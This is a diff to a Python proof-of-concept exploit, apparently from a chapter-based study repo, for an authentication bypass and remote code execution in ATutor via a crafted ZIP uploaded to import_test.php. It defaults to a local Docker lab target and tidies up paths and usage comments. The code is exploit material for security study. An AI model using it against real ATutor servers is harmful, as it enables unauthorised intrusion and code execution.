@@ -1,4 +1,8 @@
-# python .\poc_rce.py -t http://127.0.0.1:8009/ --proxy http://127.0.0.1:8080
+# Chay tu thu muc POC (file poc.zip duoc tao tai day):
+#   cd ATutor/poc/chapter_02
+#   python poc_rce.py
+# Hoac tu repo root:
+#   python ATutor/poc/chapter_02/poc_rce.py -t http://127.0.0.1:8009/
 
 import re
 import urllib.parse
@@ -9,6 +13,7 @@ import httpx   # Thay vì requests
 import hashlib
 import zipfile
 import io
+from pathlib import Path
 
 class Exploit:
     def __init__(self, target_url, proxy=None):
@@ -156,9 +161,10 @@ class Exploit:
         """
         url = f"{self.url}/mods/_standard/tests/import_test.php"
 
-        with open(zip_path, 'rb') as f:
+        zip_path = Path(zip_path)
+        with zip_path.open('rb') as f:
             files = {
-                "file": (zip_path, f, "application/x-zip-compressed"),
+                "file": (zip_path.name, f, "application/x-zip-compressed"),
             }
             # Thêm field submit_import — form yêu cầu field này để xử lý import
             data = {
@@ -184,7 +190,10 @@ class Exploit:
 
 def main():
     parser = argparse.ArgumentParser(description="POC ATutor Authentication Bypass and RCE")
-    parser.add_argument("-t", "--target", required=True, help="Target URL (e.g. https://xxx.local)")
+    parser.add_argument(
+        "-t", "--target", default="http://127.0.0.1:8009/",
+        help="Target URL (default: ATutor Docker lab http://127.0.0.1:8009/)",
+    )
     parser.add_argument("--proxy", default=None, help="Proxy URL (e.g. http://127.0.0.1:8080)")
     args = parser.parse_args()
 
@@ -222,7 +231,8 @@ def main():
     print(f"[+] Status code: {res_bypass_auth.status_code}")
     print(f"{res_bypass_auth.text}")
 
-    zip_path = exploit_bot.create_zip_file('poc.zip')
+    # Luon ghi ZIP canh script, khong phu thuoc working directory dang dung.
+    zip_path = exploit_bot.create_zip_file(str(Path(__file__).resolve().parent / 'poc.zip'))
 
     res_import = exploit_bot.import_test(zip_path=zip_path, follow_redirects=True)
     print(f"[+] Import status: {res_import.status_code}")
